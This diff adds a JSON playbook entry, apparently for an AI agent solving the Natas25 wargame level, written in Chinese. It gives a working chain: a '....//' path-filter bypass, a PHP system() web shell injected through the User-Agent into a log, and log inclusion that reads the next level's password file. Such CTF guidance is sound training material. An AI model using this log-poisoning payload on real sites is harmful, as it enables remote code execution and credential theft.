@@ -1,0 +1,33 @@
+{
+  "id": "web-natas25-log-poison-lfi",
+  "category": "web-file-inclusion",
+  "title": "Natas25：UA 注入 PHP + LFI(....//) 日志包含执行 system 读 natas26",
+  "tags": [
+    "web",
+    "natas",
+    "LFI",
+    "日志投毒",
+    "log poisoning",
+    "RCE",
+    "....//",
+    "safeinclude"
+  ],
+  "triggers": [
+    "natas25",
+    "safeinclude",
+    "logs/natas25_",
+    "HTTP_USER_AGENT",
+    "lang"
+  ],
+  "skill": "file-inclusion",
+  "budget": 2,
+  "playbook": [
+    "源码 `safeinclude(\"language/\".$_GET[\"lang\"])`：只把 `../` 删掉（`....//` 删后还原成 `../`），并挡 `natas_webpass`",
+    "`logRequest()` 把 User-Agent 写进 `/var/www/natas/natas25/logs/natas25_<session_id>.log`",
+    "先发一个带 `../` 的 lang 触发写日志，User-Agent 里放 `<?php system($_GET[\"c\"]); ?>`；再 GET `?lang=....//....//....//....//....//var/www/natas/natas25/logs/natas25_<sid>.log&c=cat /etc/natas_webpass/natas26` 让 include 执行",
+    "在**一个 run_python 脚本**里完成（取 sid -> UA 投毒 -> LFI+system），过滤掉自己的口令只留 natas26；不要 dirsearch/binwalk"
+  ],
+  "lesson": "natas25 用 safeinclude 过滤 ../ 但可用 ....// 还原；配合 UA 写日志 + LFI 包含日志实现 RCE 读 natas26。",
+  "applicability": "授权 CTF/Natas 中 safeinclude 过滤 ../、且 User-Agent 写日志可 LFI 包含的题。",
+  "status": "curated"
+}
